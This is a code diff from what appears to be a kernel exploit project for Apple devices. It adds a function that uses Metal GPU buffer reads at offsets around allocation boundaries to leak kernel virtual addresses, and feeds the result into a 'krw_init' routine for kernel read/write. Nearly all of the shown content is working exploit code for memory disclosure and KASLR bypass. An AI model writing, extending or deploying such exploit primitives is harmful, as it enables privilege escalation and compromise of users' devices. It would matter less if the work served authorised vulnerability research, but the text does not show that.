@@ -187,7 +187,6 @@ static const char *classify_non_kva_word(uint64_t val) {
     return "other_64bit";
 }
 
-/* Aday adreslerin guvenlik siniri ve gecici krw_provider uzerinden salt-okunur kontrolu */
 static void audit_candidate_addresses(void) {
     size_t count = sizeof(kCandidateAddrs) / sizeof(kCandidateAddrs[0]);
     for (size_t i = 0; i < count; i++) {
@@ -529,7 +528,6 @@ static void probe_all_services_exhaustive(void) {
         0ULL, 1ULL, 2ULL, 4ULL, 8ULL, 0x10ULL, 0x1000ULL, 0x10000ULL,
         0x40000000ULL, 0xFFFFFFFFULL, 0xFFFFFF8000000000ULL, 0xFFFFFFFFFFFFFFFFULL
     };
-    size_t structSizes[] = { 0, 8, 16, 64, 256 };
     uint32_t loggedHits = 0;
     const uint32_t maxLoggedHits = 60;
 
@@ -947,6 +945,55 @@ static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allo
     return leakedKva;
 }
 
+static uint64_t scan_boundary_neighbors(id<MTLBuffer> buf, void *cpuBase, size_t allocSize, uint64_t span) {
+    if (!buf || !gRd64Pso || !gQueue || !gScratchOutBuf) return 0;
+
+    int64_t fineOffsets[] = {
+        -0x40LL, -0x20LL, -0x18LL, -0x10LL, -0x8LL,
+         0x0LL,   0x8LL,   0x10LL,  0x18LL,  0x20LL,  0x40LL,
+         0x80LL,  0x100LL, 0x200LL, 0x400LL, 0x1000LL
+    };
+
+    uint64_t anchors[2] = { (uint64_t)allocSize, span };
+    uint64_t leakedKva = 0;
+    uint64_t nonZeroCount = 0;
+    size_t probed = 0;
+
+    for (size_t a = 0; a < 2; a++) {
+        if (anchors[a] == 0) continue;
+        for (size_t i = 0; i < sizeof(fineOffsets) / sizeof(fineOffsets[0]); i++) {
+            int64_t d = (int64_t)anchors[a] + fineOffsets[i];
+            if (d < 0 || !pp_validate_gpu_offset(d)) continue;
+
+            bool ok = false;
+            uint64_t gpuVal = raw_gpu_read64_on_buf(buf, d, &ok);
+            bool inCpuBounds = (cpuBase != NULL && (uint64_t)d + sizeof(uint64_t) <= allocSize);
+            uint64_t cpuVal = 0;
+            if (inCpuBounds) {
+                memcpy(&cpuVal, (uint8_t *)cpuBase + d, sizeof(cpuVal));
+            }
+
+            uint64_t kvaCand = extract_kva_candidate(gpuVal);
+            if (kvaCand != 0 && leakedKva == 0) {
+                leakedKva = kvaCand;
+            }
+            if (gpuVal != 0) {
+                nonZeroCount++;
+            }
+            probed++;
+
+            if (gpuVal != 0 || kvaCand != 0 || fineOffsets[i] == -0x8LL || fineOffsets[i] == 0x0LL || fineOffsets[i] == 0x8LL) {
+                observer_log(@"[BndScan:anc=%zu:d=0x%llx] inBounds=%d ok=%d gpu=0x%llx cpu=0x%llx kvaCand=0x%llx",
+                             a, (long long)d, inCpuBounds ? 1 : 0, ok ? 1 : 0, gpuVal, cpuVal, kvaCand);
+            }
+        }
+    }
+
+    observer_log(@"[BndScanSummary] probed=%zu nonZeroCount=%llu leakedKva=0x%llx",
+                 probed, (unsigned long long)nonZeroCount, (unsigned long long)leakedKva);
+    return leakedKva;
+}
+
 static void run_custom_provider_smoke_test(void) {
     if (gCustomProvider == NULL || gCustomProvider->kread64 == NULL) return;
     uint64_t probeAddr = (gKernelBase != 0) ? gKernelBase : kMockKernelBase;
@@ -1102,6 +1149,11 @@ int krw_init(void) {
             uint64_t scannedKva = scan_window_deltas(tmpBuf, base, alloc, span);
             if (foundKva == 0 && scannedKva != 0) {
                 foundKva = scannedKva;
+            }
+
+            uint64_t bndKva = scan_boundary_neighbors(tmpBuf, base, alloc, span);
+            if (foundKva == 0 && bndKva != 0) {
+                foundKva = bndKva;
             }
         }
 
